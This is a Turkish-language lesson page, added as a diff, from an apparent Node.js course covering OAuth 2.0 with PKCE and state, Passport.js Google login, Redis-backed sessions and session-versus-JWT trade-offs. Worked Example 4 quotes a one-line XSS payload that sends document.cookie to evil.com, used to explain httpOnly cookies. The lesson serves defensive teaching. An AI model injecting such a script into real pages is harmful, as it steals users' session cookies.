@@ -1,0 +1,279 @@
+<!DOCTYPE html>
+<html lang="tr"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OAuth 2.0 ve Sessions — Node.js Backend Geliştirme | Evrim Ersin Kangal</title>
+<link href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.1/dist/css/bootstrap.min.css" rel="stylesheet" integrity="sha256-DF7Zhf293AJxJNTmh5zhoYYIMs2oXitRfBjY+9L//AY=" crossorigin="anonymous">
+<link rel="shortcut icon" href="data:image/svg+xml,<svg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 100 100%22><text y=%22.9em%22 font-size=%2290%22>🔑</text></svg>">
+<link rel="stylesheet" href="/assets/css/main.css">
+<link rel="canonical" href="https://kangal.github.io/blog/nodejs/data16/">
+<style>body{font-family:Arial,sans-serif;margin:40px}.container,.post-content{text-align:justify}.post{padding-bottom:70px}pre{background:#f4f7fb;color:#003566;overflow-x:auto;font-size:14px;line-height:1.5;font-family:"Courier New",monospace;text-align:left;white-space:pre-wrap;max-width:820px;padding:12px;border-radius:4px;display:block;margin:10px 0;border-left:4px solid #1B5E20}table{border-collapse:collapse;margin:14px 0;width:100%;max-width:820px}table th,table td{border:1px solid #d8dde6;padding:8px 12px;text-align:left}table th{background:#E8F5E9;color:#1B5E20}table tr:nth-child(even) td{background:#fafbfd}h2{color:#1B5E20;border-bottom:2px solid #E8F5E9;padding-bottom:6px;margin-top:28px}h3{color:#FB8C00;margin-top:22px}.post-title{color:#1B5E20}code{background:#E8F5E9;color:#1B5E20;padding:1px 5px;border-radius:3px;font-family:"Courier New",monospace}pre code{background:none;color:inherit;padding:0}.tip-box{background:#FFFDE7;border-left:4px solid #FFC107;padding:12px 16px;margin:14px 0;border-radius:4px}.goal-box{background:#E3F2FD;border-left:4px solid #1E88E5;padding:12px 16px;margin:14px 0;border-radius:4px}.warn-box{background:#FFEBEE;border-left:4px solid #E53935;padding:12px 16px;margin:14px 0;border-radius:4px}.sum-box{background:#E8F5E9;border:1px solid #A5D6A7;padding:14px 18px;margin:18px 0;border-radius:6px}.ex{border:1px solid #d8dde6;border-left:4px solid #FB8C00;border-radius:6px;padding:12px 16px;margin:16px 0;background:#fffaf3}.ex h3{margin-top:4px}.ex .q{font-weight:bold}.ex .res{background:#E8F5E9;padding:6px 10px;border-radius:4px;margin:8px 0}.ex .hint{color:#8a4b00;font-size:0.95em}details{background:#f7f7f9;border:1px solid #e1e4e8;border-radius:4px;padding:6px 12px;margin:6px 0 12px}details summary{cursor:pointer;color:#1B5E20;font-weight:bold}.navrow{display:flex;justify-content:space-between;flex-wrap:wrap;gap:8px;margin-top:24px}</style></head>
+<body class="fixed-top-nav"><header><nav id="navbar" class="navbar navbar-light navbar-expand-sm fixed-top"><div class="container"><a class="navbar-brand title font-weight-lighter" href="https://kangal.github.io/"><span class="font-weight-bold">Evrim Ersin</span> Kangal</a><div class="collapse navbar-collapse text-right" id="navbarNav"><ul class="navbar-nav ml-auto flex-nowrap"><li class="nav-item"><a class="nav-link" href="/">about</a></li><li class="nav-item active"><a class="nav-link" href="/blog/">blog</a></li><li class="nav-item"><a class="nav-link" href="/projects/">projects</a></li></ul></div></div></nav></header>
+<div class="container mt-5"><div class="post"><header class="post-header"><h2 class="post-title">16. OAuth 2.0 ve Sessions</h2></header><article class="post-content"><div class="container">
+
+<p style="text-align:center;color:#555;font-style:italic;">Authorization Code + PKCE, Passport.js ile sosyal giriş, session vs JWT</p>
+
+<div class="goal-box"><b>🎯 Bu derste öğreneceklerin</b>
+<ul>
+<li><b>Authentication</b> (kimlik doğrulama) ile <b>authorization</b> (yetkilendirme) farkını ve OAuth 2.0'ın hangisini çözdüğünü</li>
+<li>OAuth 2.0 rollerini ve <b>Authorization Code Flow</b> adımlarını sırayla açıklamak</li>
+<li><b>PKCE</b> ve <code>state</code> parametrelerinin hangi saldırıları önlediğini; <code>code_challenge</code> hesaplamayı</li>
+<li>Passport.js ile “Google ile giriş” kurmak</li>
+<li><code>express-session</code> + Redis ile oturum yönetimi; session ve JWT'yi karşılaştırmak</li>
+</ul></div>
+
+<h2>1. Sezgi: Otel kartı</h2>
+<p>Bir otelde resepsiyon (yetkilendirme sunucusu) kimliğine bakar ve sana yalnızca <i>senin odanı</i> ve <i>spor salonunu</i> açan, 3 gün geçerli bir kart verir. Kartı alan kişi şifreni (kimliğini) bilmez; kartın neyi açtığı (kapsam) ve ne zaman biteceği (süre) sınırlıdır.</p>
+<p><b>OAuth 2.0</b> tam olarak budur: Bir uygulamanın, kullanıcının şifresini hiç görmeden, kullanıcının izniyle başka bir servisteki (Google, GitHub) verisine <b>sınırlı erişim</b> almasını sağlayan bir <b>yetkilendirme çerçevesidir</b>. “Google ile giriş” özelliği ise OAuth üzerine kurulu <b>OpenID Connect (OIDC)</b> katmanının sağladığı kimlik bilgisiyle (<code>id_token</code>) çalışır.</p>
+
+<h2>2. Roller ve terimler</h2>
+<table>
+<tr><th>Terim</th><th>Anlamı</th><th>“Google ile giriş” örneğinde</th></tr>
+<tr><td>Resource Owner</td><td>Verinin sahibi</td><td>Kullanıcı</td></tr>
+<tr><td>Client</td><td>Erişim isteyen uygulama</td><td>Senin Node.js uygulaman</td></tr>
+<tr><td>Authorization Server</td><td>Onay alıp token veren sunucu</td><td>accounts.google.com</td></tr>
+<tr><td>Resource Server</td><td>Korunan veriyi sunan API</td><td>Google People / Gmail API</td></tr>
+<tr><td><code>client_id</code> / <code>client_secret</code></td><td>Uygulamanın kimliği / gizli anahtarı</td><td>Google Cloud Console'dan alınır</td></tr>
+<tr><td><code>redirect_uri</code></td><td>Onaydan sonra dönülecek, önceden kayıtlı adres</td><td><code>https://app.com/auth/google/callback</code></td></tr>
+<tr><td><code>scope</code></td><td>İstenen izinler</td><td><code>openid email profile</code></td></tr>
+<tr><td>Authorization code</td><td>Kısa ömürlü (genelde ≤10 dk), tek kullanımlık ara kod</td><td>Callback URL'sinde <code>?code=...</code></td></tr>
+<tr><td>Access token</td><td>API'ye erişim anahtarı (kısa ömürlü)</td><td>Bearer token</td></tr>
+<tr><td>Refresh token</td><td>Yeni access token almak için uzun ömürlü anahtar</td><td><code>access_type=offline</code> ile</td></tr>
+</table>
+
+<h2>3. Authorization Code Flow + PKCE</h2>
+<pre>Tarayıcı              Node.js (Client)                 Google (Auth Server)
+   |  1) "Google ile giriş"  |                                   |
+   |------------------------&gt;|                                   |
+   |  2) 302 → accounts.google.com/o/oauth2/v2/auth              |
+   |     ?client_id&amp;redirect_uri&amp;scope&amp;state&amp;code_challenge      |
+   |&lt;------------------------|                                   |
+   |  3) Kullanıcı giriş yapar ve izin verir -------------------&gt;|
+   |  4) 302 → app.com/callback?code=XYZ&amp;state=...               |
+   |&lt;------------------------------------------------------------|
+   |------------------------&gt;| 5) POST /token                    |
+   |                         |   code + client_secret            |
+   |                         |   + code_verifier  --------------&gt;|
+   |                         |&lt;-- 6) access_token, id_token -----|
+   |                         | 7) id_token'dan e-posta/ad al,    |
+   |                         |    kullanıcıyı bul/oluştur,       |
+   |  8) Set-Cookie: sid=... |    oturum aç                      |
+   |&lt;------------------------|                                   |</pre>
+<ul>
+<li><b>Neden doğrudan token değil de “code”?</b> 4. adımdaki yönlendirme tarayıcıdan geçer (URL geçmişi, loglar). Kısa ömürlü kod oradan sızsa bile token'a çevirmek için 5. adımda sunucu-sunucu isteği ve <code>client_secret</code> / <code>code_verifier</code> gerekir.</li>
+<li><b>state:</b> Rastgele değer; 2. adımda oturuma kaydedilir, 4. adımda geri gelenle karşılaştırılır. Saldırganın kendi kodunu kurbanın tarayıcısına enjekte ettiği <b>login CSRF</b> saldırısını önler.</li>
+<li><b>PKCE</b> (Proof Key for Code Exchange, “piksi”): Client rastgele bir <code>code_verifier</code> üretir, SHA-256 özetini (<code>code_challenge</code>) 2. adımda gönderir, verifier'ın kendisini 5. adımda gönderir. Kodu çalan biri verifier'ı bilmediği için kodu token'a çeviremez. Mobil/SPA gibi <code>client_secret</code> saklayamayan istemcilerde zorunlu, sunucu uygulamalarında da önerilir (OAuth 2.1).</li>
+</ul>
+<p>PKCE formülü: <code>code_challenge = BASE64URL( SHA256( code_verifier ) )</code>, <code>code_challenge_method=S256</code>. Verifier 43–128 karakter olmalıdır. Not: token'ı doğrudan yönlendirme URL'sinde döndüren eski <b>implicit akış</b> artık önerilmez (OAuth 2.1'de kaldırıldı); bunun yerine PKCE'li Authorization Code kullanılır.</p>
+
+<h2>4. Passport.js ile Google girişi</h2>
+<p><b>Passport</b>, Express için kimlik doğrulama middleware'idir; her sağlayıcı bir <b>strategy</b> paketiyle eklenir.</p>
+<pre>npm install passport passport-google-oauth20 express-session
+
+const passport = require('passport');
+const GoogleStrategy = require('passport-google-oauth20').Strategy;
+
+passport.use(new GoogleStrategy({
+    clientID:     process.env.GOOGLE_CLIENT_ID,
+    clientSecret: process.env.GOOGLE_CLIENT_SECRET,
+    callbackURL:  '/auth/google/callback',
+  },
+  async (accessToken, refreshToken, profile, done) =&gt; {     // "verify" fonksiyonu
+    try {
+      let user = await User.findOne({ googleId: profile.id });
+      if (!user) user = await User.create({
+        googleId: profile.id,
+        email: profile.emails?.[0]?.value,
+        name: profile.displayName,
+      });
+      done(null, user);
+    } catch (err) { done(err); }
+  }
+));
+
+// Oturuma sadece id yaz, her istekte id'den kullanıcıyı oku
+passport.serializeUser((user, done) =&gt; done(null, user.id));
+passport.deserializeUser(async (id, done) =&gt; {
+  try { done(null, await User.findById(id)); } catch (e) { done(e); }
+});
+
+app.use(session({ /* bkz. bölüm 5 */ }));
+app.use(passport.initialize());
+app.use(passport.session());
+
+app.get('/auth/google', passport.authenticate('google', { scope: ['profile', 'email'], state: true }));
+app.get('/auth/google/callback',
+  passport.authenticate('google', { failureRedirect: '/login' }),
+  (req, res) =&gt; res.redirect('/dashboard'));
+
+app.post('/logout', (req, res, next) =&gt; {
+  req.logout(err =&gt; err ? next(err) : req.session.destroy(() =&gt; res.redirect('/')));
+});
+
+const ensureAuth = (req, res, next) =&gt;
+  req.isAuthenticated() ? next() : res.status(401).json({ error: 'Giriş gerekli' });
+app.get('/dashboard', ensureAuth, (req, res) =&gt; res.json({ user: req.user.name }));</pre>
+
+<h2>5. Session (oturum) yönetimi</h2>
+<p><b>Session</b> modelinde sunucu, kullanıcı verisini kendi tarafında (bellek, Redis, DB) tutar; tarayıcıya yalnızca rastgele bir <b>session id</b> içeren cookie gönderir. Her istekte cookie gelir, sunucu id ile veriyi bulur.</p>
+<pre>const session = require('express-session');
+const { RedisStore } = require('connect-redis');
+
+app.set('trust proxy', 1);              // HTTPS sonlandıran proxy (Nginx, Heroku) arkasındaysan
+app.use(session({
+  store: new RedisStore({ client: redisClient, prefix: 'sess:' }),
+  name: 'sid',                          // varsayılan 'connect.sid' yerine (teknolojiyi ele vermez)
+  secret: process.env.SESSION_SECRET,   // cookie imzası için
+  resave: false,                        // değişmeyen oturumu tekrar yazma
+  saveUninitialized: false,             // boş oturum oluşturma (KVKK/GDPR + performans)
+  rolling: true,                        // her istekte süreyi yenile
+  cookie: {
+    httpOnly: true,                     // JS (document.cookie) okuyamaz → XSS'te çalınamaz
+    secure: true,                       // sadece HTTPS
+    sameSite: 'lax',                    // çapraz site POST'larda gönderilmez → CSRF'e karşı
+    maxAge: 1000 * 60 * 60 * 24,        // 1 gün (ms)
+  },
+}));
+
+// Girişten sonra session fixation'a karşı id'yi yenile
+req.session.regenerate(err =&gt; { req.session.userId = user.id; res.redirect('/'); });</pre>
+<p>Varsayılan <code>MemoryStore</code> yalnız geliştirme içindir: süreç yeniden başlayınca oturumlar silinir, birden çok sunucu arasında paylaşılmaz ve bellek sızdırır.</p>
+
+<h3>Session ve JWT karşılaştırması</h3>
+<table>
+<tr><th></th><th>Session (stateful)</th><th>JWT (stateless, Ders 15)</th></tr>
+<tr><td>Durum nerede?</td><td>Sunucuda (Redis)</td><td>Token'ın içinde (imzalı)</td></tr>
+<tr><td>İstemciye giden</td><td>Rastgele id (cookie)</td><td>header.payload.signature</td></tr>
+<tr><td>Anında iptal (logout, ban)</td><td>Kolay: kaydı sil</td><td>Zor: süre dolana kadar geçerli (blacklist gerekir)</td></tr>
+<tr><td>Her istekte</td><td>Store'a 1 okuma</td><td>Sadece imza doğrulama (CPU)</td></tr>
+<tr><td>Ölçekleme</td><td>Ortak store gerekir</td><td>Her sunucu bağımsız doğrular</td></tr>
+<tr><td>Uygun olduğu yer</td><td>Klasik web uygulaması (aynı alan adı)</td><td>Mobil, servisler arası, farklı alan adları</td></tr>
+</table>
+
+<h2>✍️ Çözümlü Örnekler</h2>
+
+<div class="ex"><h3>Örnek 1 (kolay) — Authentication mı authorization mı?</h3>
+<p class="q">Soru: Aşağıdakileri sınıflandır: (a) kullanıcı adı/şifre kontrolü, (b) “Bu uygulama Google Drive dosyalarınızı okumak istiyor — İzin ver?”, (c) admin rolü olmayan kullanıcının <code>DELETE /users/5</code> isteğine 403, (d) “Google ile giriş” sonrası e-postanın öğrenilmesi.</p>
+<p><b>Çözüm:</b> Authentication = “<b>Kimsin?</b>”, Authorization = “<b>Neye iznin var?</b>”</p>
+<ol>
+<li>(a) Kimlik kanıtı → authentication.</li>
+<li>(b) Üçüncü taraf uygulamaya sınırlı erişim yetkisi → authorization (saf OAuth 2.0).</li>
+<li>(c) Kimlik belli, izin yok → authorization (uygulama içi, rol tabanlı).</li>
+<li>(d) Kimlik bilgisinin alınması → authentication (OpenID Connect, <code>id_token</code>).</li>
+</ol>
+<p class="res"><b>Sonuç:</b> a, d → authentication; b, c → authorization.</p></div>
+
+<div class="ex"><h3>Örnek 2 (orta) — PKCE code_challenge hesaplama</h3>
+<p class="q">Soru: <code>code_verifier = dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk</code> için S256 <code>code_challenge</code> nedir? Node.js'te nasıl üretilir?</p>
+<pre>const crypto = require('crypto');
+
+const verifier  = crypto.randomBytes(32).toString('base64url');   // 32 byte → 43 karakter
+const challenge = crypto.createHash('sha256').update(verifier).digest('base64url');
+
+// Verilen örnek:
+crypto.createHash('sha256')
+  .update('dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk')
+  .digest('base64url');
+// → 'E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM'</pre>
+<p><b>Çözüm:</b></p>
+<ol>
+<li>Verifier'ın ASCII byte'larının SHA-256 özeti alınır → 32 byte.</li>
+<li>32 byte, <b>base64url</b> ile kodlanır (<code>+</code>→<code>-</code>, <code>/</code>→<code>_</code>, sondaki <code>=</code> dolgusu atılır): ⌈32×8/6⌉ = 43 karakter.</li>
+<li>Verifier oturumda saklanır; challenge yetkilendirme URL'sine eklenir; token isteğinde verifier gönderilir ve sunucu aynı hesabı yapıp karşılaştırır.</li>
+</ol>
+<p class="res"><b>Sonuç:</b> <code>E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM</code> — RFC 7636 Ek B'deki değerle aynı (Node ile doğrulandı).</p>
+<p class="hint">⚠️ Sık hata: <code>digest('base64')</code> kullanmak. Standart base64'teki <code>+ / =</code> karakterleri URL'de bozulur ve sunucu eşleşmeyi reddeder.</p></div>
+
+<div class="ex"><h3>Örnek 3 (orta) — state kontrolünü elle yazmak</h3>
+<p class="q">Soru: Passport kullanmadan, callback'te <code>state</code> kontrolü yapan route'ları yaz. Kontrol yapılmazsa saldırgan ne yapabilir?</p>
+<pre>app.get('/auth/google', (req, res) =&gt; {
+  const state = crypto.randomBytes(16).toString('hex');
+  const verifier = crypto.randomBytes(32).toString('base64url');
+  req.session.oauth = { state, verifier };
+  const url = new URL('https://accounts.google.com/o/oauth2/v2/auth');
+  url.search = new URLSearchParams({
+    client_id: process.env.GOOGLE_CLIENT_ID,
+    redirect_uri: 'https://app.com/auth/google/callback',
+    response_type: 'code',
+    scope: 'openid email profile',
+    state,
+    code_challenge: crypto.createHash('sha256').update(verifier).digest('base64url'),
+    code_challenge_method: 'S256',
+  });
+  res.redirect(url.toString());
+});
+
+app.get('/auth/google/callback', async (req, res) =&gt; {
+  const saved = req.session.oauth;
+  delete req.session.oauth;                                   // tek kullanımlık
+  if (!saved || req.query.state !== saved.state) return res.status(403).send('Geçersiz state');
+
+  const r = await fetch('https://oauth2.googleapis.com/token', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: new URLSearchParams({
+      code: req.query.code, client_id: process.env.GOOGLE_CLIENT_ID,
+      client_secret: process.env.GOOGLE_CLIENT_SECRET,
+      redirect_uri: 'https://app.com/auth/google/callback',
+      grant_type: 'authorization_code', code_verifier: saved.verifier,
+    }),
+  });
+  const tokens = await r.json();   // { access_token, id_token, expires_in, ... }
+  // id_token doğrulanır (imza, aud, iss, exp), kullanıcı bulunur/oluşturulur, oturum açılır
+});</pre>
+<p><b>Çözüm:</b></p>
+<ol>
+<li>state 16 rastgele byte = 128 bit; tahmin edilmesi pratikte imkânsız.</li>
+<li>Kontrol yoksa: saldırgan kendi Google hesabıyla akışı başlatır, kendi <code>code</code>'unu içeren callback linkini kurbana tıklatır. Kurban <b>saldırganın hesabıyla</b> oturum açar; yüklediği dosyalar/kart bilgileri saldırganın hesabına gider (login CSRF).</li>
+<li>Kontrol varsa: kurbanın oturumunda bu state yoktur → 403.</li>
+</ol>
+<p class="res"><b>Sonuç:</b> state = oturuma bağlı tek kullanımlık rastgele değer; callback'te eşitlik kontrolü zorunlu.</p></div>
+
+<div class="ex"><h3>Örnek 4 (orta) — Cookie bayraklarını seçmek</h3>
+<p class="q">Soru: Aşağıdaki saldırılara karşı hangi cookie ayarı korur? (a) Sayfaya enjekte edilen <code>&lt;script&gt;fetch('//evil.com?c='+document.cookie)&lt;/script&gt;</code>, (b) kafede açık Wi-Fi'da HTTP trafiğinin dinlenmesi, (c) <code>evil.com</code>'daki gizli formun <code>app.com/transfer</code>'e POST atması.</p>
+<p><b>Çözüm:</b></p>
+<ol>
+<li>(a) XSS ile cookie çalma → <code>httpOnly: true</code>: <code>document.cookie</code> sid'i göstermez.</li>
+<li>(b) Ağ dinleme → <code>secure: true</code>: cookie sadece HTTPS üzerinden gönderilir (+ HSTS).</li>
+<li>(c) CSRF → <code>sameSite: 'lax'</code> (veya <code>'strict'</code>): başka siteden gelen POST'ta cookie eklenmez.</li>
+</ol>
+<p class="res"><b>Sonuç:</b> httpOnly, secure, sameSite — üçü birlikte kullanılır.</p>
+<p class="hint">⚠️ httpOnly XSS'i <i>engellemez</i>, yalnızca cookie'nin çalınmasını engeller; saldırgan script yine kullanıcının adına istek atabilir. Asıl çözüm çıktı kaçışlama + CSP'dir (Ders 17).</p></div>
+
+<div class="ex"><h3>Örnek 5 (zor) — Session mı JWT mi? Bir kullanıcıyı anında engellemek</h3>
+<p class="q">Soru: Bir bankacılık web uygulamasında yönetici, şüpheli bir hesabı <b>anında</b> devre dışı bırakabilmeli. Sistem (a) Redis session, (b) 15 dk ömürlü JWT access token + 7 gün refresh token kullanıyorsa, engelleme ne kadar sürede etkili olur? Nasıl iyileştirilir?</p>
+<p><b>Çözüm:</b></p>
+<ol>
+<li>(a) Session: Kullanıcının oturum anahtarlarını sil (kullanıcı id → session id'leri bir Set'te tutulur: <code>SMEMBERS user:42:sessions</code> → her biri için <code>DEL sess:&lt;id&gt;</code>). Sonraki istekte oturum bulunamaz → <b>anında</b> (bir sonraki istek) etkili.</li>
+<li>(b) JWT: Refresh token DB'de iptal edilse bile elindeki access token imzası geçerli olduğu sürece kabul edilir → en kötü durumda <b>15 dakika</b> daha erişim.</li>
+<li>JWT iyileştirmesi: (i) access token ömrünü 5 dk'ya indir (en kötü durum 5 dk), (ii) <code>jti</code> (token id) blacklist'ini Redis'te tut ve her istekte kontrol et (ama bu, JWT'yi stateful yapar), (iii) kullanıcıda <code>tokenVersion</code> alanı tutup token'daki sürümle karşılaştır.</li>
+</ol>
+<p class="res"><b>Sonuç:</b> Anında iptal gereksinimi baskınsa ve istemci aynı alan adındaki bir web uygulamasıysa <b>session</b> daha basit ve güvenlidir. JWT'nin avantajı (stateless doğrulama) bu gereksinimle kısmen kaybolur.</p></div>
+
+<h2>📝 Alıştırmalar</h2>
+<ol>
+<li>Authorization code neden yalnızca bir kez kullanılabilir ve kısa ömürlüdür?
+<details><summary>Cevabı göster</summary>Kod tarayıcı yönlendirmesinden geçtiği için sızabilir. Tek kullanımlık + kısa ömür (≤10 dk) sızan kodun değerini en aza indirir; ikinci kullanım girişimi sağlayıcıda alarm sebebidir.</details></li>
+<li><code>saveUninitialized: true</code> bırakılırsa ne olur?
+<details><summary>Cevabı göster</summary>Giriş yapmamış her ziyaretçi (botlar dahil) için boş oturum oluşturulur ve store'a yazılır → Redis şişer; ayrıca izin alınmadan cookie konmuş olur (KVKK/GDPR).</details></li>
+<li><code>redirect_uri</code> sağlayıcıda neden birebir kayıtlı olmalıdır?
+<details><summary>Cevabı göster</summary>Aksi hâlde saldırgan kendi sunucusunu redirect_uri yapıp authorization code'u kendisine yönlendirebilir (open redirect ile kod çalma).</details></li>
+<li>Girişten sonra <code>req.session.regenerate()</code> çağırmanın amacı nedir?
+<details><summary>Cevabı göster</summary><b>Session fixation</b>'ı önlemek: saldırganın önceden kurbana verdirdiği session id, giriş sonrası yetkili hâle gelmesin diye giriş anında yeni id üretilir.</details></li>
+</ol>
+
+<div class="sum-box"><b>📌 Özet</b>
+<ul>
+<li>OAuth 2.0 = yetkilendirme (sınırlı erişim); OIDC = onun üzerinde kimlik (<code>id_token</code>).</li>
+<li>Authorization Code Flow: yönlendir → onay → <code>code</code> → sunucudan token takası.</li>
+<li><code>state</code> login CSRF'i, PKCE (<code>BASE64URL(SHA256(verifier))</code>) kod çalınmasını önler.</li>
+<li>Passport: strategy + verify callback + serialize/deserialize.</li>
+<li>Session: Redis store, <code>httpOnly/secure/sameSite</code>, girişte regenerate; anında iptal kolay. JWT: stateless ama iptali zor.</li>
+</ul></div>
+
+
+<div class="tip-box navrow"><a href="/blog/nodejs/data15/index.html">← 15. JWT Authentication</a><a href="/blog/nodejs/">📚 Ders ana sayfası</a><a href="/blog/nodejs/data17/index.html">17. Security Best Practices →</a></div>
+
+</div></article></div></div>
+<footer class="fixed-bottom"><div class="container mt-0">© Copyright 2025 Evrim Ersin Kangal.</div></footer>
+<script src="https://cdn.jsdelivr.net/npm/jquery@3.6.0/dist/jquery.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@4.6.1/dist/js/bootstrap.min.js"></script>
+</body></html>
